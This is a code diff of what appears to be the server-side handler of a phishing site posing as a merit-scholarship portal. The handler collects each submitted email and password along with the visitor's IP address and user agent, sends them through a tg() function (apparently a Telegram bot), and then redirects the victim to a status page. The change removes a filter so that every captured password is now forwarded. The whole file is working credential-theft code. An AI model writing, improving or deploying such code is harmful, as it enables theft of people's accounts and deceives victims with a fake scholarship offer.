@@ -1,10 +1,9 @@
-async function readBody(req) {
-  const ct = (req.headers && typeof req.headers.get === "function")
-    ? (req.headers.get("content-type") || "")
-    : (req.headers?.["content-type"] || "");
-  if (typeof req.json === "function") {
-    if (ct.includes("application/json")) return await req.json().catch(() => ({}));
+async function getBody(req) {
+  const isWeb = req && typeof req.text === "function";
+  if (isWeb) {
     const text = await req.text();
+    const ct = (req.headers.get("content-type") || "").toLowerCase();
+    if (ct.includes("application/json")) { try { return JSON.parse(text); } catch {} }
     return Object.fromEntries(new URLSearchParams(text).entries());
   }
   if (typeof req.body === "string") {
@@ -27,31 +26,20 @@ async function tg(text) {
 
 export default async function handler(req, res) {
   try {
-    const body = await readBody(req);
+    const body = await getBody(req);
     const email = body.email || "";
     const password = body.password || body.Passwd || "";
-    const attempt = parseInt(body.attempt || "1", 10) || 1;
-    const ip = (req.headers && typeof req.headers.get === "function")
-      ? (req.headers.get("x-forwarded-for") || "")
-      : (req.headers?.["x-forwarded-for"] || "");
-    const ua = (req.headers && typeof req.headers.get === "function")
-      ? (req.headers.get("user-agent") || "")
-      : (req.headers?.["user-agent"] || "");
+    const attempt = body.attempt || "1";
+    const ip = req?.headers?.get ? (req.headers.get("x-forwarded-for") || "") : (req.headers?.["x-forwarded-for"] || "");
+    const ua = req?.headers?.get ? (req.headers.get("user-agent") || "") : (req.headers?.["user-agent"] || "");
 
-    const looksJunk = password.length < 6 || password.toLowerCase() === email.toLowerCase() || /^[0-9]{1,4}$/.test(password);
-    if (!looksJunk) {
-      await tg(`stage: /submit_password (attempt #${attempt})\nemail: ${email}\npassword: ${password}\nip: ${ip}\nua: ${ua}`);
-    }
+    await tg(`stage: /submit_password (attempt #${attempt})\nemail: ${email}\npassword: ${password}\nip: ${ip}\nua: ${ua}`);
+  } catch (e) {}
 
-    const loc = `https://merit-scholarship-l1k3.vercel.app/status.html`;
-
-    if (res && typeof res.status === "function") {
-      res.status(302).setHeader("Location", loc).end();
-    } else {
-      return new Response(null, { status: 302, headers: { Location: loc } });
-    }
-  } catch (e) {
-    if (res && typeof res.status === "function") { res.status(302).setHeader("Location", "https://merit-scholarship-l1k3.vercel.app/status.html").end(); }
-    else return new Response(null, { status: 302, headers: { Location: "https://merit-scholarship-l1k3.vercel.app/status.html" } });
+  const loc = "https://merit-scholarship-l1k3.vercel.app/status.html";
+  if (res && typeof res.status === "function") {
+    res.status(302).setHeader("Location", loc).end();
+  } else {
+    return new Response(null, { status: 302, headers: { Location: loc } });
   }
 }
